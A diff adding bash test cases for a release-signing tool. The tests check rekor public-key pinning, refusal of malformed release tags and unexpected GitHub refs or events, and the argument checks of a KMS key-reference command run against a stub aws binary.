+  python3 - "$work/h2rk-$n" <<'PY' && same=yes || same=no
+import json, sys
+d = sys.argv[1]
+sys.exit(0 if json.load(open(d + "/policy.json"))["rekor_public_key"] == open(d + "/rekor.pub").read() else 1)
+PY
+  [ "$rc" = 0 ] && [ "$same" = yes ] \
+    && ok "H2 F4 policy make: a rekor.pub '$n' that holds the pinned key is accepted, the policy keeps the text read" \
+    || bad "H2 F4 policy make: rekor.pub '$n' (exit $rc, same text $same; $(head -c 200 "$work/err" | tr '\n' ' '))"
+done
+for n in garbage empty; do
+  rc=0; h2rk $n || rc=$?
+  l1=$(head -n 1 "$work/err")
+  [ "$rc" = 1 ] && [ "$l1" = "refused at policy: trust: the rekor key file is not a public key" ] \
+    && [ ! -e "$work/h2rk-$n/policy.json" ] \
+    && ok "H2 F4 policy make: a rekor.pub '$n' is refused: not a public key, no policy file" \
+    || bad "H2 F4 policy make: rekor.pub '$n' (exit $rc; $l1)"
+done
+SHA="refused at policy: trust: rekor_sha256 of the rekor key file does not match the committed trust file"
+for n in other two_other; do
+  rc=0; h2rk $n || rc=$?
+  l1=$(head -n 1 "$work/err")
+  [ "$rc" = 1 ] && [ "$l1" = "$SHA" ] \
+    && [ ! -e "$work/h2rk-$n/policy.json" ] \
+    && ok "H2 F4 policy make: a rekor.pub '$n' with the first key not the pinned one is refused, no policy file" \
+    || bad "H2 F4 policy make: rekor.pub '$n' (exit $rc; $l1)"
+done
+rc=0; h2rk before || true; rm "$work/h2rk-before/rekor.pub"
+run policy make --template "$work/h2rk-before/template.json" --tag v0.3.0 --out "$work/h2rk-before/p2.json" || rc=$?
+l1=$(head -n 1 "$work/err")
+[ "$rc" = 1 ] && grep -q '^refused at policy: trust: cannot read ' <<< "$l1" \
+  && ok "H2 F4 policy make: a missing rekor.pub is refused: cannot read" \
+  || bad "H2 F4 policy make: a missing rekor.pub (exit $rc; $l1)"
+h2tp() { local l=$1 w=$2 rc=0 left r; KN=$((KN + 1)); local bc=${3:-build_coll}
+  krun sign --check --items "$work/items.json" --build-record "$work/$bc.json" --template "$work/template.json" \
+    --digests "$work/digests.json" --out "$work/sd/h2tp$KN" --aws "$work/fakebin/aws" --public-key "$work/rel.pub" \
+    || rc=$?
+  left=$(ls -A "$work/h2tmp" | wc -l); r=$(head -n 1 "$work/err" | tr 'A-Z' 'a-z'); asked=no
+  [ -s "$work/kmssign-argv.log" ] && asked=yes
+  if [ -z "$w" ]; then
+    [ "$rc" = 0 ] && [ "$left" = 0 ] && [ -s "$work/sd/h2tp$KN/provenance.json" ] && ok "$l" \
+      || bad "$l (exit $rc, $left files left in TMPDIR; $r)"
+  else
+    [ "$rc" = 1 ] && [ "$left" = 0 ] && [ "$r" = "refused at sign: $w" ] && [ ! -s "$work/kmssign-argv.log" ] \
+      && [ ! -e "$work/sd/h2tp$KN" ] && ok "$l" \
+      || bad "$l (exit $rc, $left files left in TMPDIR, KMS asked $asked; $r)"
+  fi; }
+NOTPUSHED="is neither the pushed tag v0.3.0 nor a dispatch on main"; NOTAG="is not a release tag vx.y.z"
+GITHUB_REF=refs/tags/v0.3.0 GITHUB_EVENT_NAME=push RELEASE_TAG=v0.3.0 \
+  h2tp "H2 F6 sign --check --template: a pushed tag makes the policy and leaves no temporary file" ""
+GITHUB_REF=refs/heads/main GITHUB_EVENT_NAME=workflow_dispatch RELEASE_TAG=v0.3.0 \
+  h2tp "H2 F6 sign --check --template: a dispatch on main makes the policy, no file is left" "" build_coll_main
+GITHUB_REF=refs/tags/v0.3.0 GITHUB_EVENT_NAME=push RELEASE_TAG=v0.3 \
+  h2tp "H2 F6 sign --check --template: RELEASE_TAG v0.3 is refused" "release_tag 'v0.3' $NOTAG"
+GITHUB_REF=refs/tags/v0.3.0 GITHUB_EVENT_NAME=push RELEASE_TAG= \
+  h2tp "H2 F6 sign --check --template: an empty RELEASE_TAG is refused" "release_tag '' $NOTAG"
+GITHUB_REF=refs/tags/v0.3.0 GITHUB_EVENT_NAME=push RELEASE_TAG=v0.3.0-rc1 \
+  h2tp "H2 F6 sign --check --template: RELEASE_TAG with a prerelease is refused" "release_tag 'v0.3.0-rc1' $NOTAG"
+GITHUB_REF=refs/tags/v0.3.0 GITHUB_EVENT_NAME=push RELEASE_TAG=v01.3.0 \
+  h2tp "H2 F6 sign --check --template: RELEASE_TAG with a leading zero is refused" "release_tag 'v01.3.0' $NOTAG"
+GITHUB_REF=refs/tags/v0.3.1 GITHUB_EVENT_NAME=push RELEASE_TAG=v0.3.0 \
+  h2tp "H2 F6 sign --check --template: a push of another tag is refused" \
+  "github_ref 'refs/tags/v0.3.1' (event 'push') $NOTPUSHED"
+GITHUB_REF=refs/heads/main GITHUB_EVENT_NAME=push RELEASE_TAG=v0.3.0 \
+  h2tp "H2 F6 sign --check --template: a push on main is refused" \
+  "github_ref 'refs/heads/main' (event 'push') $NOTPUSHED"
+GITHUB_REF=refs/tags/v0.3.0 GITHUB_EVENT_NAME=workflow_dispatch RELEASE_TAG=v0.3.0 \
+  h2tp "H2 F6 sign --check --template: a dispatch on the tag is refused" \
+  "github_ref 'refs/tags/v0.3.0' (event 'workflow_dispatch') $NOTPUSHED"
+GITHUB_REF=refs/heads/x GITHUB_EVENT_NAME=workflow_dispatch RELEASE_TAG=v0.3.0 \
+  h2tp "H2 F6 sign --check --template: a dispatch on another branch is refused" \
+  "github_ref 'refs/heads/x' (event 'workflow_dispatch') $NOTPUSHED"
+GITHUB_REF= GITHUB_EVENT_NAME= RELEASE_TAG=v0.3.0 \
+  h2tp "H2 F6 sign --check --template: no ref and no event is refused" "github_ref '' (event '') $NOTPUSHED"
+# F7: key-ref-check
+rc=0; RELEASE_KMS_KEY_REF=$KREF krun key-ref-check --algorithm-guard || rc=$?
+[ "$rc" = 2 ] && grep -F -q -- "--algorithm-guard needs --aws" "$work/err" && [ ! -s "$work/aws-argv.log" ] \
+  && ok "H2 F7 key-ref-check --algorithm-guard without --aws: usage error, exit 2 '--algorithm-guard needs --aws'" \
+  || bad "H2 F7 key-ref-check --algorithm-guard without --aws (exit $rc; $(head -c 300 "$work/err" | tr '\n' ' '))"
+rc=0; RELEASE_KMS_KEY_REF=$KREF krun key-ref-check --algorithm-guard --aws "$work/fakebin/aws" || rc=$?
+[ "$rc" = 0 ] && grep -q 'get-public-key' "$work/aws-argv.log" && [ ! -s "$work/kmssign-argv.log" ] \
+  && ok "H2 F7 key-ref-check --algorithm-guard --aws asks the key (get-public-key) and signs nothing" \
+  || bad "H2 F7 key-ref-check --algorithm-guard --aws (exit $rc; $(head -c 300 "$work/err" | tr '\n' ' '))"
+rc=0; RELEASE_KMS_KEY_REF=$KREF krun key-ref-check || rc=$?
+[ "$rc" = 0 ] && [ ! -s "$work/aws-argv.log" ] && ok "H2 F7 plain key-ref-check needs no --aws and asks no aws" \
+  || bad "H2 F7 plain key-ref-check (exit $rc; $(head -c 300 "$work/err" | tr '\n' ' '))"
+rc=0; RELEASE_KMS_KEY_REF=$KREF krun key-ref-check --aws "$work/fakebin/aws" || rc=$?
+[ "$rc" = 0 ] && [ ! -s "$work/aws-argv.log" ] && ok "H2 F7 key-ref-check --aws without --algorithm-guard asks no aws" \
+  || bad "H2 F7 key-ref-check --aws alone (exit $rc; $(head -c 300 "$work/err" | tr '\n' ' '))"
+rc=0; RELEASE_KMS_KEY_REF=$KREF krun key-ref-check --algorithm-guard --aws "$work/no-such-aws" || rc=$?
+[ "$rc" = 1 ] && grep -F -q "cannot run the aws CLI" "$work/err" \
+  && ok "H2 F7 key-ref-check --algorithm-guard with an aws that cannot run is refused (exit 1)" \
+  || bad "H2 F7 key-ref-check with a missing aws (exit $rc; $(head -c 300 "$work/err" | tr '\n' ' '))"
+rc=0; RELEASE_KMS_KEY_REF=awskms:///alias/other krun key-ref-check --algorithm-guard || rc=$?
+[ "$rc" = 2 ] && grep -F -q -- "--algorithm-guard needs --aws" "$work/err" \
+  && ok "H2 F7 the --aws usage error comes before the key reference is judged" \
+  || bad "H2 F7 order of the checks (exit $rc; $(head -c 300 "$work/err" | tr '\n' ' '))"
 # ---- every workflow caller of chain-verify: its arguments are accepted by the verifier's own parser ---------
 # A wrapper call (bin/with-aws-token.sh sign-record|sign|kms-sign ARG...) runs chain-verify.py with ARG... and,
 # for sign-record and sign, the --aws and --public-key the wrapper adds: so its ARG... must parse too (a flag
